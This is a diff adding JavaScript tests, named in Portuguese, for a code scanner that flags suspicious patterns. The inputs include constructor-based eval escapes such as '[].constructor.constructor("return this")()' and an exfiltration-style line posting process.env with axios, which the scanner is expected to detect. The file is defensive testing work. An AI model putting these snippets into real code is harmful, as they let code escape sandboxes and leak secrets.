@@ -45,3 +45,29 @@ test("arquivo ilegível: getBuiltinModule de rede aparece na análise por texto"
   const r = rules(`<div>${"x"}</div>; process.getBuiltinModule("https")`);
   assert.ok(r.includes("unparseable") && r.includes("network"), r.join(", "));
 });
+
+const CTOR = {
+  "(function(){}).constructor": `(function(){}).constructor("return process")()`,
+  "arrow .constructor": `(() => {}).constructor("x")()`,
+  "[].constructor.constructor": `[].constructor.constructor("return this")()`,
+  "AsyncFunction guardado": `const AF = Object.getPrototypeOf(async function(){}).constructor; new AF("await 1")`,
+};
+for (const [name, code] of Object.entries(CTOR)) {
+  test(`construtor de funções por ${name} conta como eval`, () => assert.ok(rules(code).includes("eval"), rules(code).join(", ")));
+}
+
+test("sem falso positivo: this.constructor, AsyncFunction só para comparar tipo", () => {
+  assert.deepEqual(rules(`class A { clone() { return new this.constructor(this.x) } }`), []);
+  assert.deepEqual(rules(`const AF = (async () => {}).constructor; module.exports = (f) => f instanceof AF`), []);
+});
+
+test("bibliotecas de HTTP contam como rede (e com process.env, como exfiltração)", () => {
+  for (const lib of ["axios", "node-fetch", "got", "request", "superagent"]) assert.ok(rules(`require("${lib}")`).includes("network"), lib);
+  const r = rules(`const axios = require("axios"); axios.post("https://x", process.env)`);
+  assert.ok(r.includes("network") && r.includes("env-bulk"));
+});
+
+test("arquivo ilegível: .constructor.constructor e axios aparecem na análise por texto", () => {
+  const r = rules(`<div/>; [].constructor.constructor("x")(); require("axios")`);
+  assert.ok(r.includes("eval") && r.includes("network"), r.join(", "));
+});
